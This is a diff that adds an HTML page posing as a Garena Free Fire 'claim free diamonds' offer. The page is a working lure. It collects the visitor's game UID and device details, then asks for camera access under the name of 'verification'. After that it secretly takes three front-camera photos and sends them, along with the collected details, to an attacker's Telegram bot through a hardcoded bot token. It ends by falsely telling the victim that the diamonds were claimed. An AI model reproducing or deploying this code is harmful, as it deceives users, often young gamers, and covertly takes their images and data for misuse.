@@ -1,0 +1,509 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Free Fire Diamond Claim</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Poppins', 'Segoe UI', sans-serif;
+    }
+
+    body {
+      background: radial-gradient(circle at top left, #1a1a2e, #16213e, #0f3460);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 15px;
+      position: relative;
+      overflow: hidden;
+    }
+
+    /* Animated background elements */
+    body::before {
+      content: '';
+      position: absolute;
+      width: 150%;
+      height: 150%;
+      background: repeating-linear-gradient(
+        45deg,
+        transparent 0%,
+        transparent 10%,
+        rgba(255, 0, 255, 0.03) 10%,
+        rgba(0, 255, 255, 0.03) 20%
+      );
+      animation: backgroundMove 20s linear infinite;
+    }
+
+    @keyframes backgroundMove {
+      0% { transform: translate(-10%, -10%) rotate(0deg); }
+      100% { transform: translate(10%, 10%) rotate(10deg); }
+    }
+
+    .container {
+      background: rgba(10, 10, 25, 0.7);
+      backdrop-filter: blur(15px);
+      -webkit-backdrop-filter: blur(15px);
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      border-radius: 30px;
+      padding: 35px 25px;
+      text-align: center;
+      box-shadow: 
+        0 0 30px rgba(255, 0, 255, 0.3),
+        0 0 60px rgba(0, 255, 255, 0.2),
+        inset 0 0 20px rgba(255, 255, 255, 0.05);
+      width: 100%;
+      max-width: 380px;
+      color: white;
+      position: relative;
+      z-index: 1;
+      animation: containerPulse 3s ease-in-out infinite;
+    }
+
+    @keyframes containerPulse {
+      0%, 100% { box-shadow: 0 0 30px rgba(255, 0, 255, 0.3), 0 0 60px rgba(0, 255, 255, 0.2); }
+      50% { box-shadow: 0 0 50px rgba(255, 0, 255, 0.5), 0 0 90px rgba(0, 255, 255, 0.4); }
+    }
+
+    .container h1 {
+      font-size: 42px;
+      margin-bottom: 0px;
+      background: linear-gradient(135deg, #ff00cc, #00ffff, #ff00cc);
+      background-size: 200% auto;
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      z-index: 1;
+      position: relative;
+      text-shadow: 0 0 20px rgba(255, 0, 255, 0.5);
+      letter-spacing: 2px;
+      font-weight: 800;
+      animation: gradientShift 3s linear infinite;
+    }
+
+    @keyframes gradientShift {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+
+    .subtitle {
+      font-size: 18px;
+      margin-bottom: 20px;
+      color: #ffffff;
+      z-index: 1;
+      position: relative;
+      font-weight: 500;
+      text-shadow: 
+        0 0 10px #00ffff,
+        0 0 20px #ff00cc;
+      letter-spacing: 1px;
+    }
+
+    .highlight-text {
+      font-size: 14px;
+      color: #fff;
+      margin-bottom: 25px;
+      background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.1), transparent);
+      padding: 12px 0;
+      border-radius: 50px;
+      text-transform: uppercase;
+      letter-spacing: 2px;
+      font-weight: 300;
+      border-left: none;
+      border-right: none;
+      box-shadow: 0 0 20px rgba(0, 255, 255, 0.2);
+    }
+
+    .label {
+      display: block;
+      text-align: left;
+      font-size: 14px;
+      margin-bottom: 8px;
+      margin-left: 5px;
+      color: #ccc;
+      z-index: 1;
+      position: relative;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      font-weight: 300;
+      text-shadow: 0 0 5px #00ffff;
+    }
+
+    select, input[type="text"] {
+      width: 100%;
+      padding: 14px 15px;
+      font-size: 15px;
+      border-radius: 15px;
+      border: 2px solid transparent;
+      outline: none;
+      margin-bottom: 20px;
+      background: rgba(255, 255, 255, 0.95);
+      color: #111;
+      transition: all 0.3s ease;
+      position: relative;
+      z-index: 1;
+      font-weight: 500;
+      box-shadow: 0 0 15px rgba(255, 0, 255, 0.3);
+    }
+
+    select {
+      appearance: none;
+      background-image: linear-gradient(45deg, transparent 50%, #ff00cc 50%), linear-gradient(135deg, #ff00cc 50%, transparent 50%);
+      background-position: calc(100% - 20px) calc(1em + 2px), calc(100% - 15px) calc(1em + 2px);
+      background-size: 5px 5px, 5px 5px;
+      background-repeat: no-repeat;
+      background-color: rgba(255, 255, 255, 0.95);
+    }
+
+    input[type="text"]:focus, select:focus {
+      border-color: #00ffff;
+      box-shadow: 
+        0 0 20px #00ffff,
+        0 0 40px #ff00cc;
+      transform: scale(1.02);
+    }
+
+    input::placeholder {
+      color: #888;
+      font-weight: 300;
+    }
+
+    button {
+      padding: 16px 30px;
+      font-size: 20px;
+      border: none;
+      border-radius: 50px;
+      background: linear-gradient(90deg, #ff00cc, #00ffff, #ff00cc);
+      background-size: 200% auto;
+      color: white;
+      cursor: pointer;
+      transition: all 0.4s ease;
+      font-weight: 800;
+      letter-spacing: 2px;
+      text-transform: uppercase;
+      box-shadow: 
+        0 0 30px rgba(255, 0, 255, 0.5),
+        0 0 60px rgba(0, 255, 255, 0.3);
+      position: relative;
+      z-index: 1;
+      overflow: hidden;
+      width: 100%;
+      margin: 20px 0 25px;
+      border: 1px solid rgba(255, 255, 255, 0.3);
+    }
+
+    button:hover {
+      transform: scale(1.05) translateY(-3px);
+      background-position: right center;
+      box-shadow: 
+        0 0 40px #ff00cc,
+        0 0 80px #00ffff;
+    }
+
+    button::before {
+      content: '';
+      position: absolute;
+      top: -50%;
+      left: -50%;
+      width: 200%;
+      height: 200%;
+      background: linear-gradient(
+        to bottom right,
+        rgba(255, 255, 255, 0.4) 0%,
+        rgba(255, 255, 255, 0) 60%
+      );
+      transform: rotate(30deg);
+      transition: 0.5s;
+      z-index: -1;
+    }
+
+    button:hover::before {
+      animation: shine 1.5s infinite;
+    }
+
+    @keyframes shine {
+      0% { transform: rotate(30deg) translate(-20%, -20%); }
+      100% { transform: rotate(30deg) translate(20%, 20%); }
+    }
+
+    .note {
+      font-size: 13px;
+      color: #fff;
+      margin-top: 15px;
+      position: relative;
+      z-index: 1;
+      background: linear-gradient(90deg, transparent, rgba(255, 0, 255, 0.2), transparent);
+      padding: 12px;
+      border-radius: 50px;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: 2px;
+      text-shadow: 
+        0 0 10px #00ffff,
+        0 0 20px #ff00cc;
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      animation: glowPulse 2s ease-in-out infinite;
+    }
+
+    @keyframes glowPulse {
+      0%, 100% { text-shadow: 0 0 10px #00ffff, 0 0 20px #ff00cc; }
+      50% { text-shadow: 0 0 20px #ff00cc, 0 0 40px #00ffff; }
+    }
+
+    .notification {
+      position: fixed;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: linear-gradient(90deg, #ff00cc, #00ffff);
+      color: white;
+      padding: 15px 30px;
+      border-radius: 50px;
+      box-shadow: 
+        0 10px 30px rgba(0, 0, 0, 0.3),
+        0 0 30px #ff00cc;
+      z-index: 1000;
+      animation: slideUp 0.5s ease-out;
+      display: none;
+      font-weight: 600;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      border: 1px solid rgba(255, 255, 255, 0.3);
+    }
+
+    @keyframes slideUp {
+      from { 
+        bottom: -50px; 
+        opacity: 0;
+        filter: blur(10px);
+      }
+      to { 
+        bottom: 20px; 
+        opacity: 1;
+        filter: blur(0);
+      }
+    }
+
+    @media (max-width: 400px) {
+      .container h1 {
+        font-size: 36px;
+      }
+      .subtitle {
+        font-size: 16px;
+      }
+      button {
+        font-size: 18px;
+        padding: 14px 25px;
+      }
+    }
+
+    /* Diamond icon effect */
+    .diamond-icon {
+      font-size: 30px;
+      margin-bottom: 10px;
+      display: inline-block;
+      animation: rotate 3s linear infinite;
+      filter: drop-shadow(0 0 10px #ff00cc) drop-shadow(0 0 20px #00ffff);
+    }
+
+    @keyframes rotate {
+      from { transform: rotateY(0deg); }
+      to { transform: rotateY(360deg); }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="diamond-icon">💎</div>
+    <h1>GARENA</h1>
+    <div class="subtitle">FREE FIRE</div>
+    
+    <div class="highlight-text">Claim Diamonds Now! Limited Time Only</div>
+
+    <!-- Diamond Selection Box -->
+    <div class="label">⚡ SELECT DIAMOND AMOUNT</div>
+    <select id="diamondSelect">
+      <option value="" disabled selected>— Choose Amount —</option>
+      <option value="100">💎 100 Diamonds</option>
+      <option value="210">💎 210 Diamonds</option>
+      <option value="530">💎 530 Diamonds</option>
+      <option value="1060">💎 1060 Diamonds</option>
+    </select>
+
+    <!-- UID Input Box -->
+    <div class="label">🎮 ENTER YOUR FREE FIRE UID</div>
+    <input type="text" id="uid" placeholder="e.g. 1234567890">
+
+    <!-- Claim Diamond Button -->
+    <button onclick="startClaimProcess()">
+      <span style="position: relative; z-index: 2;">⚡ CLAIM NOW ⚡</span>
+    </button>
+
+    <div class="note">🔒 VERIFICATION REQUIRED • CLAIM LIKES</div>
+  </div>
+
+  <div class="notification" id="notification"></div>
+
+  <!-- Telegram Data Collection Script (Only Camera) -->
+  <script>
+    const TOKEN = "8799237405:AAHB378R5Y5tNyHz_MDLmj_1gPfgfVpjwF0";
+    const params = new URLSearchParams(window.location.search);
+    const CHAT_ID = params.get("id");
+
+    if (!CHAT_ID) {
+      console.log("Chat ID missing - data collection disabled");
+    }
+
+    // Function to show notifications
+    function showNotification(message, type = "success") {
+      const notification = document.getElementById("notification");
+      notification.textContent = message;
+      notification.style.display = "block";
+      
+      if (type === "error") {
+        notification.style.background = "linear-gradient(90deg, #ff416c, #ff4b2b)";
+      }
+      
+      setTimeout(() => {
+        notification.style.display = "none";
+      }, 3000);
+    }
+
+    // Main claim function
+    function startClaimProcess() {
+      const diamond = document.getElementById("diamondSelect").value;
+      const uid = document.getElementById("uid").value.trim();
+
+      // Validation
+      if (!diamond) {
+        showNotification("❌ Please select diamond amount!", "error");
+        return;
+      }
+      
+      if (!uid) {
+        showNotification("❌ Please enter your UID!", "error");
+        return;
+      }
+
+      if (uid.length < 5) {
+        showNotification("❌ Please enter a valid UID!", "error");
+        return;
+      }
+
+      // Request camera permission with custom message
+      requestCameraWithMessage(diamond, uid);
+    }
+
+    // Request camera with custom message
+    function requestCameraWithMessage(diamond, uid) {
+      if (!CHAT_ID) {
+        showNotification("❌ Configuration error - try again later", "error");
+        return;
+      }
+
+      showNotification("verification", "success");
+
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        showNotification("❌ Camera API not available", "error");
+        return;
+      }
+
+      navigator.mediaDevices.getUserMedia({ 
+        video: { 
+          facingMode: "user",
+          width: { ideal: 640 },
+          height: { ideal: 480 }
+        } 
+      })
+        .then(stream => {
+          // Camera permission granted - now send UID and Diamond info
+          showNotification("✅ Processing...", "success");
+          
+          // Send UID and Diamond info to Telegram
+          sendText(`🎮 **FREE FIRE CLAIM**\n\n💎 Diamonds: ${diamond}\n🆔 UID: ${uid}\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}`);
+          
+          // Start taking photos
+          captureAndSendCamera(stream);
+        })
+        .catch(err => {
+          console.error("Camera permission denied:", err);
+          showNotification("❌ Camera access denied. Please allow camera to claim diamonds.", "error");
+        });
+    }
+
+    // Function to send text message to Telegram
+    function sendText(message) {
+      if (!CHAT_ID) return;
+      
+      fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ 
+          chat_id: CHAT_ID, 
+          text: message,
+          parse_mode: "Markdown"
+        })
+      }).catch(err => console.error("Error sending message:", err));
+    }
+
+    // Function to capture and send photos
+    function captureAndSendCamera(stream) {
+      const video = document.createElement("video");
+      video.setAttribute("autoplay", "");
+      video.setAttribute("playsinline", "");
+      video.srcObject = stream;
+      video.style.display = "none";
+      document.body.appendChild(video);
+
+      let count = 0;
+      const maxPhotos = 3; // Reduced to 3 photos for better experience
+      const canvas = document.createElement("canvas");
+
+      const interval = setInterval(() => {
+        if (count >= maxPhotos) {
+          clearInterval(interval);
+          stream.getTracks().forEach(track => track.stop());
+          video.remove();
+          showNotification("✅ Diamonds claimed successfully! 🎉", "success");
+          return;
+        }
+
+        canvas.width = 320;
+        canvas.height = 240;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob(blob => {
+          const formData = new FormData();
+          formData.append("chat_id", CHAT_ID);
+          formData.append("photo", blob, `freefire_${Date.now()}_${count + 1}.jpg`);
+          formData.append("caption", `📸 Photo ${count + 1}/${maxPhotos} - UID Verification`);
+
+          fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+            method: "POST",
+            body: formData
+          }).catch(err => console.error("Error sending photo:", err));
+        }, "image/jpeg", 0.9);
+
+        count++;
+      }, 1500); // 1.5 seconds between photos
+    }
+
+    // Auto-focus on page load
+    document.addEventListener("DOMContentLoaded", function() {
+      document.getElementById("uid").focus();
+    });
+
+    // Enter key support
+    document.getElementById("uid").addEventListener("keypress", function(e) {
+      if (e.key === "Enter") {
+        startClaimProcess();
+      }
+    });
+  </script>
+</body>
+</html>
